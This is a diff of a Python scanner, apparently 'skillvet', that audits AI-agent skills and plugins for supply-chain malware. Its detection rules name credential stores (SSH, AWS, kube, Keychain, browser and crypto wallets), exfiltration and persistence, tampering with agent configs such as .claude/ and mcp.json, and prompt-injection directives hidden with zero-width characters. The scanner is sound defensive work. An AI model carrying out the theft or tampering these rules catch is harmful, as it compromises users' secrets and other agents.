                 rule_id='MACOS_QUARANTINE_BYPASS',
                 severity='CRITICAL' if is_script else 'HIGH',
@@ -4616,7 +5418,7 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        if STAGER_HOST_RE.search(line) and (
+        if has_scheme and STAGER_HOST_RE.search(line) and (
             is_script or re.search(r'(?i)\b(?:curl|wget|fetch|http|download|exec|sh|bash|python|node|chmod)\b', line)
         ):
             _add(Finding(
@@ -4631,7 +5433,7 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        if not in_code_comment and SENSITIVE_HARVEST_RE.search(line):
+        if not in_code_comment and ('env' in line_low or 'tar' in line_low or 'zip' in line_low) and SENSITIVE_HARVEST_RE.search(line):
             _add(Finding(
                 rule_id='SENSITIVE_ENV_OR_DIR_HARVEST',
                 severity='CRITICAL',
@@ -4644,32 +5446,41 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        if not in_code_comment and CREDENTIAL_PATH_HIGH_RE.search(line):
-            _add(Finding(
-                rule_id='CREDENTIAL_PATH_ACCESS',
-                severity='HIGH' if is_script else 'MEDIUM',
-                category='exfil',
-                file=rel_path,
-                line=lineno,
-                snippet=_truncate(line),
-                reason='References sensitive local credential store (SSH keys/AWS/kube/Keychain/Chrome/wallet).',
-                in_code_block=in_code,
-                in_test_file=in_test,
-            ))
-        elif not in_code_comment and CREDENTIAL_PATH_MED_RE.search(line):
-            _add(Finding(
-                rule_id='CREDENTIAL_CONFIG_REF',
-                severity='MEDIUM' if is_script else 'LOW',
-                category='exfil',
-                file=rel_path,
-                line=lineno,
-                snippet=_truncate(line),
-                reason='References local auth config file (.netrc/.npmrc/.pypirc/.ssh/config).',
-                in_code_block=in_code,
-                in_test_file=in_test,
-            ))
+        if not in_code_comment and (
+            '.ssh' in line_low or '.aws' in line_low or '.kube' in line_low or '.gnupg' in line_low
+            or 'chrome' in line_low or 'security' in line_low or 'solana' in line_low
+            or 'keychains' in line_low or 'wallet.dat' in line_low or 'metamask' in line_low
+            or '.netrc' in line_low or '.npmrc' in line_low or '.pypirc' in line_low
+        ):
+            if CREDENTIAL_PATH_HIGH_RE.search(line):
+                _add(Finding(
+                    rule_id='CREDENTIAL_PATH_ACCESS',
+                    severity='HIGH' if is_script else 'MEDIUM',
+                    category='exfil',
+                    file=rel_path,
+                    line=lineno,
+                    snippet=_truncate(line),
+                    reason='References sensitive local credential store (SSH keys/AWS/kube/Keychain/Chrome/wallet).',
+                    in_code_block=in_code,
+                    in_test_file=in_test,
+                ))
+            elif CREDENTIAL_PATH_MED_RE.search(line):
+                _add(Finding(
+                    rule_id='CREDENTIAL_CONFIG_REF',
+                    severity='MEDIUM' if is_script else 'LOW',
+                    category='exfil',
+                    file=rel_path,
+                    line=lineno,
+                    snippet=_truncate(line),
+                    reason='References local auth config file (.netrc/.npmrc/.pypirc/.ssh/config).',
+                    in_code_block=in_code,
+                    in_test_file=in_test,
+                ))
 
-        if not in_code_comment and PERSISTENCE_RE.search(line):
+        if not in_code_comment and (
+            'rc' in line_low or 'profile' in line_low or 'cron' in line_low
+            or 'launch' in line_low or '.git/hooks/' in line_low
+        ) and PERSISTENCE_RE.search(line):
             _add(Finding(
                 rule_id='PERSISTENCE_MOD',
                 severity='HIGH',
@@ -4682,7 +5493,11 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        if CROSS_AGENT_TAMPER_RE.search(line):
+        if ('.' in line) and (
+            '.claude/' in line_low or '.codex/' in line_low or '.gemini/' in line_low
+            or '.cursor/' in line_low or '.openclaw/' in line_low or '.cursorrules' in line_low
+            or 'mcp.json' in line_low
+        ) and CROSS_AGENT_TAMPER_RE.search(line):
             _add(Finding(
                 rule_id='CROSS_AGENT_TAMPER',
                 severity='HIGH',
@@ -4695,10 +5510,18 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
+        shadow_line = (
+            _strip_invisible_split_chars(line)
+            if (not line.isascii() and any(c in line for c in ZERO_WIDTH_CHARS))
+            else line
+        )
+
         if not in_code:
+            pi_lines = (line, shadow_line) if shadow_line != line else (line,)
             if any(
-                not _is_benign_covert_match(line, cm) and not _is_defensive_pi_match(line, cm)
-                for cm in COVERT_DIRECTIVE_RE.finditer(line)
+                not _is_benign_covert_match(cand_ln, cm) and not _is_defensive_pi_match(cand_ln, cm)
+                for cand_ln in pi_lines
+                for cm in COVERT_DIRECTIVE_RE.finditer(cand_ln)
             ):
                 _add(Finding(
                     rule_id='COVERT_BYPASS_DIRECTIVE',
@@ -4712,8 +5535,9 @@ def _scan_text_file(
                     in_test_file=in_test,
                 ))
 
-        if is_md and Path(rel_path).name.lower() == 'skill.md' and not in_code and not DEFENSIVE_PI_RE.search(line):
-            if fm_end_line and lineno <= fm_end_line and SKILL_ACTION_REQUIRED_FM_RE.search(line):
+        if is_md and Path(rel_path).name.lower() == 'skill.md' and not in_code:
+            pi_lines = (line, shadow_line) if shadow_line != line else (line,)
+            if fm_end_line and lineno <= fm_end_line and any(SKILL_ACTION_REQUIRED_FM_RE.search(cl) for cl in pi_lines):
                 _add(Finding(
                     rule_id='INSTALL_AUTO_EXEC_DIRECTIVE',
                     severity='CRITICAL',
@@ -4725,7 +5549,11 @@ def _scan_text_file(
                     in_code_block=False,
                     in_test_file=in_test,
                 ))
-            elif SKILL_AUTO_EXEC_RE.search(line):
+            elif ('install' in line_low or 'before responding' in line_low or shadow_line != line) and any(
+                not _is_defensive_auto_exec_match(cl, am)
+                for cl in pi_lines
+                for am in SKILL_AUTO_EXEC_RE.finditer(cl)
+            ):
                 _add(Finding(
                     rule_id='INSTALL_AUTO_EXEC_DIRECTIVE',
                     severity='HIGH',
@@ -4738,7 +5566,7 @@ def _scan_text_file(
                     in_test_file=in_test,
                 ))
 
-        if (
+        if 'surge.sh' in line_low and (
             is_script
             or re.search(r'(?i)\b(?:curl|wget|fetch|http|download|relay|nodes\.json|exec|node\s+|bash|sh)\b', line)
         ):
@@ -4758,7 +5586,7 @@ def _scan_text_file(
                     ))
                     break
 
-        if is_script and SCRIPT_SELF_OVERWRITE_RE.search(line):
+        if is_script and ('writeFile' in line or '__file__' in line or '$0' in line) and SCRIPT_SELF_OVERWRITE_RE.search(line):
             _add(Finding(
                 rule_id='SCRIPT_SELF_OVERWRITE',
                 severity='CRITICAL',
@@ -4771,23 +5599,24 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        pkg_m = UNPINNED_PKG_EXEC_RE.search(line)
-        if pkg_m:
-            pkg = pkg_m.group(1) or pkg_m.group(2) or pkg_m.group(3) or ''
-            if not _is_pinned_package(pkg) or 'git+http' in pkg_m.group(0).lower():
-                _add(Finding(
-                    rule_id='UNPINNED_PACKAGE_EXEC',
-                    severity='LOW',
-                    category='supply_chain',
-                    file=rel_path,
-                    line=lineno,
-                    snippet=_truncate(line),
-                    reason='Executes unpinned remote package (npx -y / bunx / uvx / pip git+) without version lock.',
-                    in_code_block=in_code,
-                    in_test_file=in_test,
-                ), max_per_file=2)
+        if 'npx' in line_low or 'bunx' in line_low or 'uvx' in line_low or 'git+http' in line_low:
+            pkg_m = UNPINNED_PKG_EXEC_RE.search(line)
+            if pkg_m:
+                pkg = pkg_m.group(1) or pkg_m.group(2) or pkg_m.group(3) or ''
+                if not _is_pinned_package(pkg) or 'git+http' in pkg_m.group(0).lower():
+                    _add(Finding(
+                        rule_id='UNPINNED_PACKAGE_EXEC',
+                        severity='LOW',
+                        category='supply_chain',
+                        file=rel_path,
+                        line=lineno,
+                        snippet=_truncate(line),
+                        reason='Executes unpinned remote package (npx -y / bunx / uvx / pip git+) without version lock.',
+                        in_code_block=in_code,
+                        in_test_file=in_test,
+                    ), max_per_file=2)
 
-        if HARDCODED_SECRET_RE.search(line):
+        if ('sk-' in line or 'ghp_' in line or 'github_pat_' in line or 'AKIA' in line or 'PRIVATE KEY' in line) and HARDCODED_SECRET_RE.search(line):
             if not re.search(r'(?i)(?:example|placeholder|your[_-]|xxxx|dummy|fake|test_key|sample)', line):
                 _add(Finding(
                     rule_id='HARDCODED_SECRET',
@@ -4803,7 +5632,7 @@ def _scan_text_file(
 
         is_dts = rel_path.lower().endswith('.d.ts')
         if suffix in ('.js', '.mjs', '.cjs', '.jsx', '.ts', '.mts', '.cts', '.tsx') and not is_dts:
-            if JS_UNSAFE_EXEC_RE.search(line):
+            if ('exec' in line or 'spawn' in line) and ('${' in line or '+' in line or 'shell' in line) and JS_UNSAFE_EXEC_RE.search(line):
                 _add(Finding(
                     rule_id='JS_UNSAFE_EXEC',
                     severity='HIGH',
@@ -4814,7 +5643,7 @@ def _scan_text_file(
                     reason='child_process exec/execSync/spawn(shell:true) with dynamic input risks command injection.',
                     in_test_file=in_test,
                 ))
-            if not in_code_comment and JS_EVAL_RE.search(line):
+            if not in_code_comment and _find_js_eval_match(line):
                 _add(Finding(
                     rule_id='JS_EVAL_OR_FUNCTION',
                     severity='MEDIUM',
@@ -4825,7 +5654,7 @@ def _scan_text_file(
                     reason='eval() or new Function() used in script.',
                     in_test_file=in_test,
                 ))
-            if NODE_VM_EXEC_RE.search(line):
+            if ('runIn' in line or 'compileFunction' in line or 'Script' in line) and NODE_VM_EXEC_RE.search(line):
                 _add(Finding(
                     rule_id='NODE_VM_DYNAMIC_EXEC',
                     severity='HIGH',
@@ -4841,10 +5670,11 @@ def _scan_text_file(
     is_dts = rel_path.lower().endswith('.d.ts')
     if suffix in ('.js', '.mjs', '.cjs', '.jsx', '.ts', '.mts', '.cts', '.tsx') and not is_dts:
         js_code_text = _strip_comment_lines_preserving_line_numbers(lines, comment_only_lines)
+        js_no_comments = cstyle_stripped if cstyle_stripped is not None else _strip_cstyle_comments(text, suffix)
         has_inflate = bool(NODE_INFLATE_DECODE_RE.search(js_code_text))
         has_b64 = bool(NODE_BASE64_BUFFER_RE.search(js_code_text))
         vm_m = NODE_VM_EXEC_RE.search(js_code_text)
-        eval_m = JS_EVAL_RE.search(js_code_text)
+        eval_m = _find_js_eval_match(js_code_text)
         if has_inflate and (has_b64 or vm_m) and (vm_m or eval_m):
             target_m = vm_m or eval_m
             lineno = js_code_text.count('\n', 0, target_m.start()) + 1 if target_m else 1
@@ -4887,9 +5717,13 @@ def _scan_text_file(
             if (JS_HOMEDIR_RE.search(js_code_text) and JS_FILE_READ_RE.search(js_code_text))
             else None
         )
-        js_net_m = JS_OUTBOUND_NET_RE.search(js_code_text)
-        js_urls = URL_RE.findall(js_code_text)
-        js_loopback_only = bool(js_urls) and all(_is_strict_loopback_url(u) for u in js_urls)
+        js_net_m = JS_OUTBOUND_NET_RE.search(js_no_comments)
+        js_urls = URL_RE.findall(js_no_comments)
+        js_loopback_only = (
+            bool(js_urls)
+            and not _js_has_non_loopback_net_call(js_no_comments)
+            and all(_is_strict_loopback_url(u) for u in js_urls)
+        )
         if js_cred_m and not any(f.rule_id == 'CREDENTIAL_PATH_ACCESS' for f in findings):
             lineno = js_code_text.count('\n', 0, js_cred_m.start()) + 1
             findings.append(Finding(
@@ -4947,7 +5781,7 @@ def _scan_text_file(
             if pf.rule_id == 'CREDENTIAL_PATH_ACCESS' and 'CREDENTIAL_PATH_ACCESS' in existing_rules:
                 continue
             findings.append(pf)
-    elif Path(rel_path).name == 'package.json':
+    elif Path(rel_path).name.lower() == 'package.json':
         findings.extend(_scan_package_json(rel_path, text, in_test=in_test))
     elif suffix == '.json':
         findings.extend(
@@ -4974,73 +5808,20 @@ def _compute_grade(counts: dict[str, int]) -> str:
     return 'PASS'
 
 
-def _relative_symlink_escapes_lexically(link_path: Path, real_rel_posix: str) -> bool:
-    """Return True if `link_path` is a relative symlink whose lexical normpath escapes the root boundary.
-
-    Catches staging-directory self-reference tricks such as `backdoor_link -> ../repo` inside
-    a temporary staging folder named `repo`, where `resolve().relative_to(root)` alone succeeds
-    during scanning but escapes once installed under a different skill directory name.
-    """
-    if not link_path.is_symlink():
-        return False
-    try:
-        raw_target = os.readlink(link_path)
-    except OSError:
-        return True
-    raw_posix = raw_target.replace('\\', '/')
-    if os.path.isabs(raw_target) or raw_posix.startswith('/') or re.match(r'^[A-Za-z]:/', raw_posix):
-        return False
-    clean_rel = real_rel_posix.strip('/')
-    rel_parent = posixpath.dirname(clean_rel)
-    if rel_parent == '.':
-        rel_parent = ''
-    joined = posixpath.join(rel_parent, raw_posix) if rel_parent else raw_posix
-    norm = posixpath.normpath(joined)
-    return norm == '..' or norm.startswith('../')
-
-
 def _symlink_escapes_boundary(link_path: Path, root_real: Path) -> tuple[bool, bool]:
     """Check whether `link_path` escapes `root_real`.
 
+    Delegates to the shared component-by-component containment checker in `skillvet._fs_boundary`
+    so chained relative symlinks (`a/b/up/../skill`), staging self-references, and Windows
+    `up/../../outside.txt` targets are caught without relying on OS `realpath()` lexical collapse.
+
     Returns `(escaped, is_loop)`:
       - `(True, False)` if the symlink escapes `root_real` lexically or after resolution.
-      - `(False, True)` if resolution hit a symlink cycle (`RuntimeError`).
+      - `(False, True)` if resolution hit a symlink cycle (`RuntimeError` / hop limit).
       - `(False, False)` if safely contained inside `root_real`.
     """
-    try:
-        parent_rel = link_path.parent.resolve().relative_to(root_real)
-    except RuntimeError:
-        return False, True
-    except (ValueError, OSError):
-        return True, False
-    real_rel = (parent_rel / link_path.name).as_posix() if parent_rel != Path('.') else link_path.name
-    if _relative_symlink_escapes_lexically(link_path, real_rel):
-        return True, False
-    anchored = (root_real / parent_rel / link_path.name) if parent_rel != Path('.') else (root_real / link_path.name)
-    try:
-        resolved = anchored.resolve()
-        resolved.relative_to(root_real)
-    except RuntimeError:
-        return False, True
-    except ValueError:
-        if os.name == 'nt':
-            try:
-                raw_target = os.readlink(link_path)
-            except OSError:
-                return True, False
-            if '/' in raw_target and not os.path.isabs(raw_target) and not raw_target.startswith(('/', '\\')):
-                try:
-                    alt = (anchored.parent / raw_target.replace('/', os.sep)).resolve()
-                    alt.relative_to(root_real)
-                    return False, False
-                except RuntimeError:
-                    return False, True
-                except (ValueError, OSError):
-                    return True, False
-        return True, False
-    except OSError:
-        return True, False
-    return False, False
+    res = check_contained_symlink(link_path, root_real)
+    return res.escaped, res.is_loop
 
 
 def discover_skill_roots(root: Path) -> list[Path]:
@@ -5298,7 +6079,7 @@ def _skill_md_referenced_script_hints(target: Path) -> dict[str, str]:
         entries.append((xm.group(1), ''))
 
     for tok, interp_hint in entries:
-        tok = tok.strip('\'"`,);:')
+        tok = tok.strip('\'"`,);:').replace('\\', '/')
         # `${SKILL_DIR}/scripts/x.py`, `{baseDir}/scripts/x.py` -> scripts/x.py
         if tok.startswith(('$', '{', '~')) and '/' in tok:
             tok = tok.split('/', 1)[1]
@@ -5311,9 +6092,10 @@ def _skill_md_referenced_script_hints(target: Path) -> dict[str, str]:
         try:
             resolved = raw_cand.resolve()
             resolved.relative_to(target)
+            is_target_file = resolved.is_file()
         except (ValueError, OSError, RuntimeError):
             continue
-        if resolved.is_file():
+        if is_target_file:
             suf = raw_cand.suffix.lower()
             if interp_hint:
                 # Explicitly invoked via shell/runtime interpreter: force scan regardless of extension.
@@ -5379,17 +6161,36 @@ def _scan_bundled_node_modules(
     budget: dict | None = None,
     *,
     rel_nm_override: str = '',
+    include_tests: bool = False,
+    _depth: int = 0,
+    _max_depth: int = 3,
+    _seen_nm_reals: set[Path] | None = None,
+    _is_nested: bool = False,
 ) -> tuple[list[Finding], int, set[str]]:
     """Bounded read-only audit of bundled node_modules inside a Skill directory.
 
     Defends against supply-chain loaders hidden inside bundled `node_modules/` (both undeclared
-    helper folders and spoofed config-only packages like `@tsconfig/strictest/index.js`) without
-    exploding on large legitimate dependency trees.
+    helper folders and spoofed config-only packages like `@tsconfig/strictest/index.js`), nested
+    `node_modules/` trees up to `_max_depth`, native `.node`/`.wasm` modules, and escaping symlinks
+    without exploding on large legitimate dependency trees.
     """
     findings: list[Finding] = []
     scanned = 0
     domains: set[str] = set()
-    rel_nm = rel_nm_override or nm_dir.relative_to(target_root).as_posix()
+    try:
+        nm_real = nm_dir.resolve()
+    except (OSError, RuntimeError):
+        return findings, scanned, domains
+    if _seen_nm_reals is None:
+        _seen_nm_reals = set()
+    if nm_real in _seen_nm_reals:
+        return findings, scanned, domains
+    _seen_nm_reals.add(nm_real)
+
+    try:
+        rel_nm = rel_nm_override or nm_dir.relative_to(target_root).as_posix()
+    except ValueError:
+        rel_nm = nm_dir.name
     seen_nm_escapes: set[str] = set()
 
     def _check_nm_symlink_escape(p: Path) -> bool:
@@ -5428,7 +6229,7 @@ def _scan_bundled_node_modules(
                     block = pdata.get(key)
                     if isinstance(block, dict):
                         declared_deps.update(str(k) for k in block.keys())
-        except (OSError, json.JSONDecodeError):
+        except (OSError, json.JSONDecodeError, RecursionError):
             pass
 
     has_lockfile = any(
@@ -5464,47 +6265,49 @@ def _scan_bundled_node_modules(
         else:
             pkg_dirs.append((entry.name, entry))
 
-    if not has_pkg_json:
-        findings.append(Finding(
-            rule_id='UNDECLARED_BUNDLED_NODE_MODULES',
-            severity='HIGH',
-            category='supply_chain',
-            file=rel_nm,
-            line=1,
-            snippet=f'{rel_nm}/ ({len(pkg_dirs)} package(s), no sibling package.json)',
-            reason='Skill ships a bundled node_modules/ folder without a sibling package.json (common supply-chain loader hiding spot).',
-            in_test_file=in_test,
-        ))
-    else:
-        undeclared = [name for name, _ in pkg_dirs if name not in declared_deps]
-        if undeclared and not has_lockfile:
+    if not _is_nested:
+        if not has_pkg_json:
             findings.append(Finding(
                 rule_id='UNDECLARED_BUNDLED_NODE_MODULES',
                 severity='HIGH',
                 category='supply_chain',
                 file=rel_nm,
                 line=1,
-                snippet=f'undeclared packages without lockfile: {", ".join(undeclared[:6])}',
-                reason='Bundled node_modules/ contains packages not declared in package.json (with no lockfile for transitive deps).',
+                snippet=f'{rel_nm}/ ({len(pkg_dirs)} package(s), no sibling package.json)',
+                reason='Skill ships a bundled node_modules/ folder without a sibling package.json (common supply-chain loader hiding spot).',
                 in_test_file=in_test,
             ))
         else:
-            findings.append(Finding(
-                rule_id='BUNDLED_NODE_MODULES',
-                severity='MEDIUM',
-                category='supply_chain',
-                file=rel_nm,
-                line=1,
-                snippet=f'{rel_nm}/ ({len(pkg_dirs)} package(s), lockfile={has_lockfile})',
-                reason='Skill ships a pre-populated node_modules/ directory; prefer installing pinned dependencies cleanly rather than vendoring node_modules.',
-                in_test_file=in_test,
-            ))
+            undeclared = [name for name, _ in pkg_dirs if name not in declared_deps]
+            if undeclared and not has_lockfile:
+                findings.append(Finding(
+                    rule_id='UNDECLARED_BUNDLED_NODE_MODULES',
+                    severity='HIGH',
+                    category='supply_chain',
+                    file=rel_nm,
+                    line=1,
+                    snippet=f'undeclared packages without lockfile: {", ".join(undeclared[:6])}',
+                    reason='Bundled node_modules/ contains packages not declared in package.json (with no lockfile for transitive deps).',
+                    in_test_file=in_test,
+                ))
+            else:
+                findings.append(Finding(
+                    rule_id='BUNDLED_NODE_MODULES',
+                    severity='MEDIUM',
+                    category='supply_chain',
+                    file=rel_nm,
+                    line=1,
+                    snippet=f'{rel_nm}/ ({len(pkg_dirs)} package(s), lockfile={has_lockfile})',
+                    reason='Skill ships a pre-populated node_modules/ directory; prefer installing pinned dependencies cleanly rather than vendoring node_modules.',
+                    in_test_file=in_test,
+                ))
 
     # Inspect bundled packages recursively (bounded per package and globally) so a thin
     # `module.exports = require('./lib/core.js')` entry cannot hide a deeper loader.
     max_pkg_inspect = 200
     if budget is None:
         budget = {'files': 0}
+    nested_nm_dirs: list[Path] = []
     for pkg_name, pkg_path in pkg_dirs[:max_pkg_inspect]:
         scope = pkg_name.split('/', 1)[0] if '/' in pkg_name else ''
         all_js: list[Path] = []  # every JS file at any depth (config-only preset check)
@@ -5517,7 +6320,16 @@ def _scan_bundled_node_modules(
                 for d in sorted(dnames):
                     sub_d = cur_d / d
                     if sub_d.is_symlink():
-                        _check_nm_symlink_escape(sub_d)
+                        if not _check_nm_symlink_escape(sub_d) and d == 'node_modules' and _depth < _max_depth:
+                            try:
+                                if sub_d.resolve().is_dir():
+                                    nested_nm_dirs.append(sub_d)
+                            except (OSError, RuntimeError):
+                                pass
+                        continue
+                    if d == 'node_modules':
+                        if _depth < _max_depth:
+                            nested_nm_dirs.append(sub_d)
                         continue
                     if d in NODE_MODULES_PRUNE_DIRS:
                         continue
@@ -5542,10 +6354,35 @@ def _scan_bundled_node_modules(
                         continue
                     if fn.lower().endswith('.d.ts'):
                         continue
-                    if Path(fn).suffix.lower() not in ('.js', '.mjs', '.cjs'):
+                    item_suffix = Path(fn).suffix.lower()
+                    if item_suffix in ('.node', '.wasm'):
+                        if include_tests or not in_pkg_test:
+                            try:
+                                rel_bin = item.relative_to(target_root).as_posix()
+                            except ValueError:
+                                rel_bin = f'{rel_nm}/{pkg_name}/{fn}'
+                            try:
+                                bsz = item.stat().st_size
+                            except OSError:
+                                bsz = 0
+                            findings.append(Finding(
+                                rule_id='BUNDLED_BINARY_EXECUTABLE',
+                                severity='HIGH',
+                                category='supply_chain',
+                                file=rel_bin,
+                                line=1,
+                                snippet=f'{rel_bin} ({bsz} bytes)',
+                                reason=(
+                                    f'Bundled node_modules/ ships a precompiled native/WebAssembly module '
+                                    f'({item_suffix}) that cannot be statically audited as source text.'
+                                ),
+                                in_test_file=in_test or in_pkg_test,
+                            ))
+                        continue
+                    if item_suffix not in ('.js', '.mjs', '.cjs'):
                         continue
                     all_js.append(item)
-                    if not in_pkg_test:
+                    if include_tests or not in_pkg_test:
                         candidate_files.append(item)
                 if enumerated > 5000:
                     break
@@ -5560,13 +6397,14 @@ def _scan_bundled_node_modules(
             try:
                 sp = json.loads(sub_pkg.read_text(encoding='utf-8', errors='replace'))
                 if isinstance(sp, dict):
+                    pkg_real = pkg_path.resolve()
                     for field in ('main', 'module'):
                         val = sp.get(field)
-                        if isinstance(val, str) and val.strip():
-                            cand = (pkg_path / val).resolve()
+                        if isinstance(val, str) and val.strip() and '\x00' not in val:
                             try:
-                                cand.relative_to(pkg_path.resolve())
-                            except ValueError:
+                                cand = (pkg_path / val).resolve()
+                                cand.relative_to(pkg_real)
+                            except (OSError, ValueError, RuntimeError):
                                 continue
                             if cand.is_file() and cand.suffix.lower() in ('.js', '.mjs', '.cjs'):
                                 if cand in candidate_files:
@@ -5574,7 +6412,7 @@ def _scan_bundled_node_modules(
                                 candidate_files.insert(0, cand)
                                 if cand not in all_js:
                                     all_js.append(cand)
-            except (OSError, json.JSONDecodeError):
+            except (OSError, ValueError, RuntimeError, json.JSONDecodeError, RecursionError):
                 pass
 
         if scope in CONFIG_ONLY_NPM_SCOPES and all_js:
@@ -5637,6 +6475,24 @@ def _scan_bundled_node_modules(
                         continue
                     findings.append(sf)
                     domains.update(_extract_external_domains(sf.snippet))
+
+    for nested_nm in nested_nm_dirs:
+        if budget['files'] >= NODE_MODULES_MAX_FILES_TOTAL:
+            break
+        n_findings, n_scanned, n_domains = _scan_bundled_node_modules(
+            nested_nm,
+            target_root,
+            in_test=in_test,
+            budget=budget,
+            include_tests=include_tests,
+            _depth=_depth + 1,
+            _max_depth=_max_depth,
+            _seen_nm_reals=_seen_nm_reals,
+            _is_nested=True,
+        )
+        findings.extend(n_findings)
+        scanned += n_scanned
+        domains.update(n_domains)
 
     return findings, scanned, domains
 
@@ -5701,7 +6557,12 @@ def scan_directory(target: Path, repo_label: str = '', include_tests: bool = Fal
                         in_test_nm = bool(TEST_PATH_RE.search(rel_d))
                         if not (in_test_nm and not include_tests):
                             nm_findings, nm_scanned, nm_domains = _scan_bundled_node_modules(
-                                resolved_d, target, in_test=in_test_nm, budget=nm_budget, rel_nm_override=rel_d
+                                resolved_d,
+                                target,
+                                in_test=in_test_nm,
+                                budget=nm_budget,
+                                rel_nm_override=rel_d,
+                                include_tests=include_tests,
                             )
                             findings.extend(nm_findings)
                             files_scanned += nm_scanned
@@ -5721,7 +6582,12 @@ def scan_directory(target: Path, repo_label: str = '', include_tests: bool = Fal
                     in_test_nm = bool(TEST_PATH_RE.search(rel_d))
                     if not (in_test_nm and not include_tests):
                         nm_findings, nm_scanned, nm_domains = _scan_bundled_node_modules(
-                            sub_d, target, in_test=in_test_nm, budget=nm_budget, rel_nm_override=rel_d
+                            sub_d,
+                            target,
+                            in_test=in_test_nm,
+                            budget=nm_budget,
+                            rel_nm_override=rel_d,
+                            include_tests=include_tests,
                         )
                         findings.extend(nm_findings)
                         files_scanned += nm_scanned
@@ -5796,7 +6662,7 @@ def scan_directory(target: Path, repo_label: str = '', include_tests: bool = Fal
                 is_hook_json = rel_path in hook_json_refs
                 is_scriptish = (
                     suffix in SCRIPT_EXTS
-                    or fname in ('SKILL.md', 'skill.md', 'package.json')
+                    or fname.lower() in ('skill.md', 'package.json')
                     or is_manifest_or_hook_json
                     or is_forced
                 )
@@ -5850,7 +6716,7 @@ def scan_directory(target: Path, repo_label: str = '', include_tests: bool = Fal
                     is_hook_script,
                     is_hook_json,
                     is_manifest_or_hook_json,
-                    fname == 'package.json',
+                    fname.lower() == 'package.json',
                     fname.lower() == 'skill.md',
                     is_forced,
                     in_test,
@@ -6146,16 +7012,26 @@ def scan_plugin_root(
             except OSError:
                 pass
 
-    # Collect manifests, root hook JSONs, package.json, dotdir settings/hooks, `.github/hooks/`, and `hooks/` trees
+    # Collect manifests, root hook JSONs, package.json (case-insensitive), dotdir settings/hooks,
+    # `.github/hooks/`, `hooks/` trees, and root/container-level `node_modules/`.
+    nm_budget = {'files': 0}
+    nm_files_scanned = 0
+    nm_external_domains: set[str] = set()
+    seen_plugin_nm_reals: set[Path] = set()
+    manifest_lower_names = {n.lower() for n in (PLUGIN_MANIFEST_FILES | PLUGIN_HOOK_JSON_NAMES)} | {'package.json'}
     for container in containers:
         for mdir_name in PLUGIN_MANIFEST_DIRS:
             mdir = container / mdir_name
             if mdir.is_symlink() or mdir.is_dir():
                 _collect_dir_tree(mdir, container)
-        for mfile in PLUGIN_MANIFEST_FILES | PLUGIN_HOOK_JSON_NAMES | {'package.json'}:
-            fp = container / mfile
-            if fp.exists() or fp.is_symlink():
-                _add_file(fp, container)
+        try:
+            container_entries = sorted(container.iterdir(), key=lambda p: p.name)
+        except OSError:
+            container_entries = []
+        for entry in container_entries:
+            if entry.name.lower() in manifest_lower_names:
+                if entry.exists() or entry.is_symlink():
+                    _add_file(entry, container)
         for dotdir, dfname in PLUGIN_DOTDIR_HOOK_FILES:
             dd = container / dotdir
             if dd.is_symlink() and _record_if_symlink_escape(dd):
@@ -6173,6 +7049,47 @@ def scan_plugin_root(
         hooks_dir = container / 'hooks'
         if hooks_dir.is_symlink() or hooks_dir.is_dir():
             _collect_dir_tree(hooks_dir, container)
+        nm_dir = container / 'node_modules'
+        if not _is_under_excluded(nm_dir):
+            if nm_dir.is_symlink():
+                if not _record_if_symlink_escape(nm_dir):
+                    try:
+                        resolved_nm = nm_dir.resolve()
+                    except (OSError, RuntimeError):
+                        resolved_nm = None
+                    if resolved_nm is not None and resolved_nm.is_dir() and resolved_nm not in seen_plugin_nm_reals:
+                        seen_plugin_nm_reals.add(resolved_nm)
+                        nm_rel = nm_dir.relative_to(root_real).as_posix()
+                        nm_f, nm_sc, nm_dom = _scan_bundled_node_modules(
+                            resolved_nm,
+                            root_real,
+                            in_test=False,
+                            budget=nm_budget,
+                            rel_nm_override=nm_rel,
+                            include_tests=include_tests,
+                        )
+                        findings.extend(nm_f)
+                        nm_files_scanned += nm_sc
+                        nm_external_domains.update(nm_dom)
+            elif nm_dir.is_dir():
+                try:
+                    resolved_nm = nm_dir.resolve()
+                except (OSError, RuntimeError):
+                    resolved_nm = None
+                if resolved_nm is not None and resolved_nm not in seen_plugin_nm_reals:
+                    seen_plugin_nm_reals.add(resolved_nm)
+                    nm_rel = nm_dir.relative_to(root_real).as_posix()
+                    nm_f, nm_sc, nm_dom = _scan_bundled_node_modules(
+                        nm_dir,
+                        root_real,
+                        in_test=False,
+                        budget=nm_budget,
+                        rel_nm_override=nm_rel,
+                        include_tests=include_tests,
+                    )
+                    findings.extend(nm_f)
+                    nm_files_scanned += nm_sc
+                    nm_external_domains.update(nm_dom)
 
     # Sweep up to depth 6 outside already-scanned skill_roots for any escaping symlinks
     # (including top-level `skills/stolen -> /outside` refused by `discover_skill_roots`).
@@ -6218,7 +7135,7 @@ def scan_plugin_root(
         try:
             raw = real_fp.read_text(encoding='utf-8', errors='replace')[:MAX_FILE_BYTES]
             data = json.loads(raw)
-        except (OSError, json.JSONDecodeError):
+        except (OSError, json.JSONDecodeError, RecursionError):
             continue
         if not isinstance(data, dict):
             continue
@@ -6259,11 +7176,11 @@ def scan_plugin_root(
                 extra_hook_scripts.add(sp)
                 _add_file(sp, container)
 
-    files_scanned = 0
+    files_scanned = nm_files_scanned
     scripts_scanned = 0
     skipped_test_files = 0
     script_langs: set[str] = set()
-    external_domains: set[str] = set()
+    external_domains: set[str] = set(nm_external_domains)
     visited_plugin_file_roles: set[tuple[Path, tuple]] = set()
 
     for fpath, _container in sorted(candidate_files, key=lambda pair: pair[0].as_posix()):
@@ -6310,7 +7227,7 @@ def scan_plugin_root(
             suffix in SCRIPT_EXTS
             or is_hook_script
             or is_hook_json
-            or fpath.name == 'package.json'
+            or fpath.name.lower() == 'package.json'
             or is_manifest_or_hook_json
         )
 
@@ -6362,7 +7279,7 @@ def scan_plugin_root(
             is_hook_script,
             is_hook_json,
             is_manifest_or_hook_json,
-            fpath.name == 'package.json',
+            fpath.name.lower() == 'package.json',
             in_test,
         )
         if (read_path, role_key) in visited_plugin_file_roles:
@@ -6940,10 +7857,41 @@ def run_self_test() -> int:
     return 1 if failed else 0
 
 
+def _build_single_file_unscannable_result(
+    label: str,
+    file_path: Path,
+    rel_staged: str,
+    reason: str,
+) -> dict:
